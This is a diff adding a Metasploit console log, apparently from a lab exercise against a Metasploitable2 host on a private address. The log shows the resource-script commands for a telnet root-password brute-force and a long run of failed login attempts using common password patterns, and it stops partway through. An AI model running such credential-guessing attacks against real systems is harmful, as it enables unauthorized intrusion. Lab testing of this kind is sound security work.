@@ -1,0 +1,81 @@
+[1m[34m[*][0m Spooling to file /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/B06_telnet_root.log...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> use auxiliary/scanner/telnet/telnet_login
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> set RHOSTS 192.168.153.136
+[0mRHOSTS => 192.168.153.136
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> set RPORT 23
+[0mRPORT => 23
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> set STOP_ON_SUCCESS false
+[0mSTOP_ON_SUCCESS => false
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> set VERBOSE true
+[0mVERBOSE => true
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> set THREADS 4
+[0mTHREADS => 4
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> set USERNAME root
+[0mUSERNAME => root
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> set PASS_FILE /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/big.txt
+[0mPASS_FILE => /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/big.txt
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B06_telnet_root.rc)> run
+[0m[1m[33m[!][0m 192.168.153.136:23    - No active DB -- Credential data will not be saved!
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin1 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin12 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin123 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin1234 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin2024 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin2025 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin! (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin@ (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:msfadmin# (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password1 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password12 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password123 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password1234 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password2024 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password2025 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password! (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password@ (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:password# (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:123456 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:1234561 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:12345612 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:123456123 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:1234561234 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:1234562024 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:1234562025 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:123456! (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:123456@ (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:123456# (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root1 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root12 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root123 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root1234 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root2024 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root2025 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root! (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root@ (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:root# (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin1 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin12 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin123 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin1234 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin2024 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin2025 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin! (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin@ (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:admin# (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat1 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat12 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat123 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat1234 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat2024 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat2025 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat! (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat@ (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:tomcat# (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:postgres (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:postgres1 (Incorrect: )
+[1m[31m[-][0m 192.168.153.136:23    - 192.168.153.136:23 - LOGIN FAILED: root:postgres12 (Incorrect: )
